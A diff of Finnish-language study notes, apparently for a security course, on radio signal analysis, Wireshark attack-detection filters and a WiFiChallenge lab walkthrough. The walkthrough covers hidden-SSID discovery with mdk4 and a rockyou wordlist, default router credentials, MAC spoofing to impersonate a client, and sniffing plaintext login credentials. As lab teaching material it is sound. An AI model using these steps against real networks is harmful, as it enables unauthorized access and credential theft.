@@ -1,8 +1,8 @@
 <!DOCTYPE html>
 <html lang="fi">
 <head>
-    <meta charset="utf-8">
-    <title>h7 - Analyysi</title>
+    <meta charset="UTF-8">
+    <title>7 - Analyysi</title>
 </head>
 <body>
 
@@ -37,17 +37,26 @@
 
 <h3>Aaltoja harjaamassa</h3>
 
-<p><strong>Tiedoston nimeäminen:</strong>
-<code>foo_433.92M_1000k.cs8</code></p>
+<p>Tiedoston nimeämisessä huomioitavaa:</p>
+
+<pre><code>foo_433.92M_1000k.cs8</code></pre>
 
 <ul>
-    <li><code>433.92M</code> = keskitaajuus</li>
-    <li><code>1000k</code> = näytteenottotaajuus</li>
+    <li><code>433.92M</code> = keskitaajuus.</li>
+    <li><code>1000k</code> = näytteenottotaajuus.</li>
 </ul>
 
 <p><strong>Complex16s-tiedoston muuttaminen rtl_433-yhteensopivaan muotoon:</strong></p>
 
 <pre><code>mv Recorded-HackRF-20250411_183354-433_92MHz-2MSps-2MHz.complex16s Recorded-HackRF-20250411_183354_433.92M_2000k.cs8</code></pre>
+
+<p>Muunnoksessa tiedoston nimi muutetaan rtl_433:n tunnistamaan muotoon.</p>
+
+<p><strong>rtl_433 – automaattinen analyysi:</strong></p>
+
+<pre><code>rtl_433 -r foo_433.92M_1000k.cs8</code></pre>
+
+<p>Komento analysoi tiedostoon tallennetun radiosignaalin.</p>
 
 <p><strong>URH – signaalin analysointi:</strong></p>
 
@@ -55,107 +64,177 @@
     <li>Avaa tiedosto URH:ssa.</li>
     <li>Valitse Autodetect parameters.</li>
     <li>Tarkista Samples per Symbol.</li>
-    <li>Korjaa tarvittaessa.</li>
+    <li>Korjaa arvo tarvittaessa.</li>
     <li>Siirry Analysis-välilehdelle.</li>
     <li>Valitse View data as: Hex.</li>
     <li>Kokeile Differential Encoding ja Substitution.</li>
     <li>Tutki tulosta.</li>
 </ol>
 
+<p><strong>Samples per Symbol:</strong> Tarkista, että arvo vastaa signaalin pulsseja. Yksittäiset mittaukset voivat vaihdella hieman, joten tarkastele useita pulsseja.</p>
+
+<p><strong>Decoding:</strong> Kokeile dekoodauksia ja tarkastele, tuottavatko ne johdonmukaisia bittikuvioita. Älä oleta, että kaikki signaalit käyttävät samaa dekoodausta.</p>
+
 <h3>h5 Labratakki</h3>
 
-<p><strong>Verkkoliikenteen tallentaminen:</strong>
-<code>tcpdump -i h3-eth0 -w capture.pcap</code>
-(Korvaa tarvittaessa verkkokortti ja muuta tiedoston nimi).</p>
+<p><strong>Verkkoliikenteen tallentaminen:</strong></p>
 
-<p><strong>ARP-taulun näyttäminen:</strong>
-<code>arp -n</code>.</p>
+<pre><code>tcpdump -i h3-eth0 -w capture.pcap</code></pre>
 
-<p><strong>TCP SYN-Flood -hyökkäyksen todentaminen:</strong>
-<code>tcp.flags.syn == 1 &amp;&amp; tcp.flags.ack == 0</code>.</p>
+<p>Korvaa tarvittaessa verkkokortin nimi ja tiedoston nimi. Tallennus lopetetaan Ctrl + C.</p>
 
-<h3>WiFi – WiFiChallenge Lab</h3>
+<p><strong>ARP-taulun näyttäminen:</strong></p>
 
-<h4>Tehtävä 2 – WLAN-asiakkaan MAC-osoite</h4>
+<pre><code>arp -n</code></pre>
+
+<p><strong>Wireshark – hyökkäysten tunnistaminen:</strong></p>
+
+<table>
+    <tr>
+        <th>Hyökkäys</th>
+        <th>Mitä tarkastellaan?</th>
+        <th>Wireshark-suodatin tai havainto</th>
+    </tr>
+    <tr>
+        <td>ARP Poisoning</td>
+        <td>ARP-taulu, IP–MAC-yhdistelmät</td>
+        <td>ARP-paketit ja Duplicate IP address -ilmoitukset</td>
+    </tr>
+    <tr>
+        <td>ICMP Spoofing</td>
+        <td>IP Source ja Ethernet Source</td>
+        <td><code>icmp.type == 0</code></td>
+    </tr>
+    <tr>
+        <td>TCP Session Hijacking</td>
+        <td>TCP Source Port, Destination Port, SEQ ja ACK</td>
+        <td>TCP-pakettien järjestys ja poikkeavat arvot</td>
+    </tr>
+    <tr>
+        <td>TCP SYN-Flood</td>
+        <td>Toistuvat SYN-paketit ilman ACK-vastausta</td>
+        <td><code>tcp.flags.syn == 1 &amp;&amp; tcp.flags.ack == 0</code></td>
+    </tr>
+</table>
+
+<p><strong>Muista:</strong> yksittäinen paketti tai suodattimen osuma ei vielä todista hyökkäyksen onnistumista. Tarkastele liikenteen kokonaisuutta ja vertaa havaintoja harjoituksen tulosteisiin.</p>
+
+<h2>WiFi – WiFiChallenge Lab 2.1</h2>
+
+<p>Harjoituksessa tutkitaan WLAN-verkkoja, niiden asiakkaita, piilotettuja verkkoja ja verkkoliikennettä.</p>
+
+<h3>Tehtävä 2 – WLAN-asiakkaan MAC-osoite</h3>
 
 <p><strong>Tavoite:</strong> Selvitä wifi-IT-verkkoon liittyneen asiakkaan MAC-osoite.</p>
 
+<h4>Vaihe 1: Tarkista verkkoliitännät</h4>
+
+<pre><code>iw dev</code></pre>
+
+<p>Etsi tulosteesta wlan70 ja tarkista, että sen tyyppi on monitor.</p>
+
+<h4>Vaihe 2: Käynnistä WLAN-liikenteen kuuntelu</h4>
+
+<pre><code>sudo airodump-ng wlan70</code></pre>
+
+<h4>Vaihe 3: Etsi asiakkaan MAC-osoite</h4>
+
 <ol>
-    <li>Tarkista langattomat verkkoliitännät:
-        <pre><code>iw dev</code></pre>
-    </li>
-    <li>Etsi tulosteesta wlan70. Sen tyypin pitää olla monitor.</li>
-    <li>Käynnistä WLAN-liikenteen kuuntelu:
-        <pre><code>sudo airodump-ng wlan70</code></pre>
-    </li>
     <li>Etsi tulosteesta wifi-IT-verkko.</li>
+    <li>Etsi verkkoon liittynyt asiakas.</li>
     <li>Lue asiakkaan MAC-osoite STATION-sarakkeesta.</li>
 </ol>
 
-<p><strong>Muista:</strong></p>
-<ul>
-    <li>BSSID = tukiaseman MAC-osoite.</li>
-    <li>ESSID = WLAN-verkon nimi.</li>
-    <li>STATION = asiakkaan MAC-osoite.</li>
-</ul>
+<p><strong>Tärkeät sarakkeet:</strong></p>
 
-<h4>Tehtävä 3 – Probe-tiedon selvittäminen</h4>
+<table>
+    <tr>
+        <th>Sarake</th>
+        <th>Merkitys</th>
+    </tr>
+    <tr>
+        <td>BSSID</td>
+        <td>Tukiaseman MAC-osoite</td>
+    </tr>
+    <tr>
+        <td>ESSID</td>
+        <td>WLAN-verkon nimi</td>
+    </tr>
+    <tr>
+        <td>CH</td>
+        <td>Kanava</td>
+    </tr>
+    <tr>
+        <td>PWR</td>
+        <td>Signaalin voimakkuus</td>
+    </tr>
+    <tr>
+        <td>STATION</td>
+        <td>Asiakkaan MAC-osoite</td>
+    </tr>
+</table>
+
+<h3>Tehtävä 3 – Probe-tiedon selvittäminen</h3>
 
 <p><strong>Tavoite:</strong> Selvitä, mitä WLAN-verkkoa tietty laite etsii.</p>
 
+<h4>Vaihe 1: Käynnistä kuuntelu</h4>
+
+<pre><code>sudo airodump-ng wlan70</code></pre>
+
+<h4>Vaihe 2: Etsi laite</h4>
+
+<pre><code>78:C1:A7:BF:72:46</code></pre>
+
+<h4>Vaihe 3: Selvitä Probe-tieto</h4>
+
 <ol>
-    <li>Käynnistä WLAN-liikenteen kuuntelu:
-        <pre><code>sudo airodump-ng wlan70</code></pre>
-    </li>
-    <li>Etsi MAC-osoite:
-        <pre><code>78:C1:A7:BF:72:46</code></pre>
-    </li>
     <li>Tarkastele tulosteen alaosaa.</li>
-    <li>Etsi kyseisen laitteen Probe-tieto.</li>
+    <li>Etsi kyseiseen MAC-osoitteeseen liittyvä Probe-tieto.</li>
     <li>Kirjaa löydetty verkon nimi.</li>
 </ol>
 
 <p><strong>Muista:</strong> Probe kertoo, mitä WLAN-verkkoa laite etsii.</p>
 
-<h4>Tehtävä 4 – Piilotetun WLAN-verkon nimen selvittäminen</h4>
+<h3>Tehtävä 4 – Piilotetun WLAN-verkon nimen selvittäminen</h3>
 
 <p><strong>Tavoite:</strong> Selvitä piilotetun tukiaseman ESSID.</p>
 
-<p><strong>Vaihe 1: Luo sanalista</strong></p>
+<h4>Vaihe 1: Luo sanalista</h4>
 
-<pre><code>sudo cat /root/rockyou-top100000.txt | awk '{print "wifi-" $1}' > ~/wifi-rockyou.txt</code></pre>
+<pre><code>sudo cat /root/rockyou-top100000.txt | awk '{print "wifi-" $1}' &gt; ~/wifi-rockyou.txt</code></pre>
 
 <p>Komento lisää jokaisen sanalistan rivin alkuun wifi- ja tallentaa uuden listan tiedostoon wifi-rockyou.txt.</p>
 
-<p><strong>Vaihe 2: Käynnistä mdk4</strong></p>
+<h4>Vaihe 2: Käynnistä mdk4</h4>
 
 <pre><code>sudo mdk4 wlan70 p -t F0:9F:C2:6A:88:26 -f /root/wifi-rockyou.txt</code></pre>
 
 <p><strong>Komennon osat:</strong></p>
 
 <ul>
-    <li>wlan70 = käytettävä verkkoliitäntä.</li>
-    <li>p = probe-tila.</li>
-    <li>-t = kohteen BSSID.</li>
-    <li>-f = käytettävä sanalista.</li>
+    <li><code>wlan70</code> = käytettävä verkkoliitäntä.</li>
+    <li><code>p</code> = probe-tila.</li>
+    <li><code>-t</code> = kohteen BSSID.</li>
+    <li><code>-f</code> = käytettävä sanalista.</li>
 </ul>
 
-<p><strong>Vaihe 3: Selvitä vastaus</strong></p>
+<h4>Vaihe 3: Selvitä vastaus</h4>
 
 <ol>
     <li>Anna työkalun suorittaa etsintä harjoitusympäristössä.</li>
     <li>Etsi tulosteesta löytynyt ESSID.</li>
 </ol>
 
-<h4>Tehtävä 5 – Piilotetun tukiaseman reitittimen flag</h4>
+<h3>Tehtävä 5 – Piilotetun tukiaseman reitittimen flag</h3>
 
 <p><strong>Tavoite:</strong> Muodosta yhteys wifi-free-verkkoon ja etsi reitittimen flag.</p>
 
-<p><strong>Vaihe 1: Luo asetustiedosto</strong></p>
+<h4>Vaihe 1: Luo asetustiedosto</h4>
 
 <pre><code>sudo nano free.conf</code></pre>
 
-<p>Lisää tiedostoon:</p>
+<p>Harjoituksessa käytetty asetustiedosto:</p>
 
 <pre><code>network={
     ssid="wifi-free"
@@ -163,35 +242,40 @@
     scan_ssid=1
 }</code></pre>
 
-<p>Tallenna tiedosto Ctrl + O, Enter ja poistu Ctrl + X.</p>
+<p>Tallenna Ctrl + O, Enter ja poistu Ctrl + X.</p>
 
-<p><strong>Vaihe 2: Muodosta WLAN-yhteys</strong></p>
+<h4>Vaihe 2: Muodosta WLAN-yhteys</h4>
 
 <pre><code>sudo wpa_supplicant -Dnl80211 -iwlan2 -c /root/free.conf</code></pre>
 
-<p><strong>Vaihe 3: Hae IP-osoite</strong></p>
+<h4>Vaihe 3: Hae IP-osoite</h4>
 
 <pre><code>sudo dhclient wlan2 -v</code></pre>
 
-<p><strong>Vaihe 4: Avaa reitittimen kirjautumissivu</strong></p>
+<h4>Vaihe 4: Avaa reitittimen kirjautumissivu</h4>
 
 <pre><code>http://192.168.16.1/login.php</code></pre>
 
 <p>Kokeile oletustunnuksia:</p>
 
-<p><strong>Vaihe 5: Etsi flag</strong></p>
+<ul>
+    <li>Käyttäjätunnus: admin</li>
+    <li>Salasana: admin</li>
+</ul>
+
+<h4>Vaihe 5: Etsi flag</h4>
 
 <p>Kirjaudu sisään ja etsi flag reitittimen hallintasivulta.</p>
 
-<h4>Tehtävä 6 – WiFi-Guest-verkon reitittimen flag</h4>
+<h3>Tehtävä 6 – WiFi-Guest-verkon reitittimen flag</h3>
 
 <p><strong>Tavoite:</strong> Selvitä asiakkaan MAC-osoite, vaihda oma MAC-osoite, tallenna WLAN-liikennettä ja etsi kirjautumistiedot Wiresharkista.</p>
 
-<h5>Vaihe 1: Luo WLAN-asetustiedosto</h5>
+<h4>Vaihe 1: Luo WLAN-asetustiedosto</h4>
 
 <pre><code>sudo nano open.conf</code></pre>
 
-<p>Lisää tiedostoon:</p>
+<p>Harjoituksessa käytetty asetustiedosto:</p>
 
 <pre><code>network={
     ssid="wifi-guest"
@@ -200,7 +284,7 @@
 
 <p>Tallenna Ctrl + O, Enter ja poistu Ctrl + X.</p>
 
-<h5>Vaihe 2: Muodosta WLAN-yhteys</h5>
+<h4>Vaihe 2: Muodosta WLAN-yhteys</h4>
 
 <pre><code>sudo wpa_supplicant -Dnl80211 -iwlan2 -c open.conf</code></pre>
 
@@ -212,11 +296,7 @@
 
 <pre><code>http://192.168.10.1</code></pre>
 
-<p>Kirjautumissivu avautuu.</p>
-
-<h5>Vaihe 3: Selvitä verkkoon liittyneen asiakkaan MAC-osoite</h5>
-
-<p>Käynnistä monitor mode:</p>
+<h4>Vaihe 3: Selvitä asiakkaan MAC-osoite</h4>
 
 <pre><code>sudo airmon-ng start wlan0</code></pre>
 
@@ -230,67 +310,69 @@
     <li>Kirjaa asiakkaan MAC-osoite muistiin.</li>
 </ol>
 
-<p>Harjoituksessa löydetty MAC-osoite oli:</p>
+<h4>Vaihe 4: Vaihda MAC-osoite</h4>
 
-<pre><code>B0:72:BF:44:B0:49</code></pre>
-
-<h5>Vaihe 4: Vaihda oma MAC-osoite</h5>
-
-<p><strong>Pysäytä Network Manager:</strong></p>
+<p>Pysäytä Network Manager:</p>
 
 <pre><code>sudo systemctl stop NetworkManager</code></pre>
 
-<p><strong>Aseta wlan2-liitäntä alas:</strong></p>
+<p>Aseta wlan2-liitäntä alas:</p>
 
 <pre><code>sudo ip link set wlan2 down</code></pre>
 
-<p><strong>Vaihda MAC-osoite:</strong></p>
+<p>Vaihda MAC-osoite harjoituksessa löydettyyn osoitteeseen:</p>
 
 <pre><code>sudo macchanger -m B0:72:BF:44:B0:49 wlan2</code></pre>
 
-<p><strong>Käynnistä wlan2 uudelleen:</strong></p>
+<p>Käynnistä wlan2 uudelleen:</p>
 
 <pre><code>sudo ip link set wlan2 up</code></pre>
 
-<p><strong>Hae IP-osoite uudelleen:</strong></p>
+<p>Hae IP-osoite uudelleen:</p>
 
 <pre><code>sudo dhclient -v wlan2</code></pre>
 
-<h5>Vaihe 5: Tallenna WLAN-liikenne</h5>
-
-<p>Käynnistä liikenteen tallennus:</p>
+<h4>Vaihe 5: Tallenna WLAN-liikenne</h4>
 
 <pre><code>sudo airodump-ng wlan0mon --manufacturer --wps --band abg -c 6 -w scan1.cap</code></pre>
 
-<p><strong>Parametrit:</strong></p>
+<p>Komennon parametrit:</p>
 
 <ul>
-    <li>--manufacturer = näyttää valmistajatietoja.</li>
-    <li>--wps = näyttää WPS-tietoja.</li>
-    <li>--band abg = valitsee tuetut taajuusalueet.</li>
-    <li>-c 6 = kuuntelee kanavaa 6.</li>
-    <li>-w scan1.cap = tallentaa liikenteen tiedostoon.</li>
+    <li><code>--manufacturer</code> = näyttää valmistajatietoja.</li>
+    <li><code>--wps</code> = näyttää WPS-tietoja.</li>
+    <li><code>--band abg</code> = valitsee tuetut taajuusalueet.</li>
+    <li><code>-c 6</code> = valitsee kanavan 6.</li>
+    <li><code>-w scan1.cap</code> = tallentaa liikenteen tiedostoon.</li>
 </ul>
 
-<p>Anna tallennuksen pyöriä riittävän kauan ja lopeta se Ctrl + C -näppäimillä.</p>
+<p>Lopeta tallennus Ctrl + C.</p>
 
-<h5>Vaihe 6: Etsi kirjautumistiedot Wiresharkista</h5>
+<h4>Vaihe 6: Etsi kirjautumistiedot Wiresharkista</h4>
 
 <ol>
     <li>Avaa scan1.cap Wiresharkissa.</li>
-    <li>Kirjoita display filter -kenttään:
-        <pre><code>http</code></pre>
-    </li>
+    <li>Kirjoita Display Filter -kenttään:</li>
+</ol>
+
+<pre><code>http</code></pre>
+
+<ol start="3">
     <li>Selaa HTTP-paketteja.</li>
     <li>Etsi POST-pyyntö osoitteeseen /login.php.</li>
-    <li>Valitse paketti ja avaa Hypertext Transfer Protocol -kohta.</li>
+    <li>Avaa paketin Hypertext Transfer Protocol -kohta.</li>
     <li>Etsi HTML Form URL Encoded -osio.</li>
     <li>Lue Username- ja Password-kenttien arvot.</li>
 </ol>
 
-<h5>Vaihe 7: Kirjaudu reitittimeen ja etsi flag</h5>
+<p><strong>Harjoituksessa löytyneet kirjautumistiedot:</strong></p>
 
-<p>Avaa selaimessa:</p>
+<ul>
+    <li>Username: free2</li>
+    <li>Password: 5LqwccmTg6C39y</li>
+</ul>
+
+<h4>Vaihe 7: Kirjaudu reitittimeen ja etsi flag</h4>
 
 <pre><code>https://192.168.10.1/login.php</code></pre>
 
@@ -301,7 +383,7 @@
     <li>Etsi flag reitittimen hallintasivulta.</li>
 </ol>
 
-<h4>H6 – Tärkeimmät WiFi-käsitteet</h4>
+<h3>WiFi – tärkeimmät käsitteet</h3>
 
 <table>
     <tr>
@@ -338,11 +420,48 @@
     </tr>
 </table>
 
-<h2>Lähteet</h2>
+<h3>WiFi – soveltaminen CTF-tehtävissä</h3>
 
-<p>
-    <a href="index.html">Takaisin etusivulle</a>
-</p>
+<p>WiFiChallenge-harjoituksen verkkoliitännät, MAC-osoitteet, IP-osoitteet ja kanavat ovat ympäristökohtaisia. Älä oleta, että seuraava CTF-tehtävä käyttää samoja arvoja.</p>
+
+<table>
+    <tr>
+        <th>Jos tehtävä kysyy...</th>
+        <th>Mistä aloitat?</th>
+    </tr>
+    <tr>
+        <td>WLAN-verkkojen tunnistaminen</td>
+        <td><code>iw dev</code> ja <code>airodump-ng</code></td>
+    </tr>
+    <tr>
+        <td>Tukiaseman MAC-osoite</td>
+        <td>BSSID</td>
+    </tr>
+    <tr>
+        <td>Asiakkaan MAC-osoite</td>
+        <td>STATION</td>
+    </tr>
+    <tr>
+        <td>Asiakkaan etsimä verkko</td>
+        <td>Probe-tiedot</td>
+    </tr>
+    <tr>
+        <td>Verkkoliikenteen tallentaminen</td>
+        <td>airodump-ng ja tallennustiedosto</td>
+    </tr>
+    <tr>
+        <td>Tallenteen tutkiminen</td>
+        <td>Wireshark ja display filter -suodattimet</td>
+    </tr>
+    <tr>
+        <td>Kirjautumistietojen etsiminen</td>
+        <td>Kirjautumispyynnöt ja niiden sisältö</td>
+    </tr>
+</table>
+
+<p><strong>Muista:</strong> selvitä aina ensin tehtävän tavoite, käytettävissä olevat verkkoliitännät ja kohteen tiedot. Korvaa esimerkkien osoitteet ja nimet tehtävässä löytyvillä arvoilla.</p>
+
+<p><a href="index.html">Takaisin etusivulle</a></p>
 
 </body>
 </html>
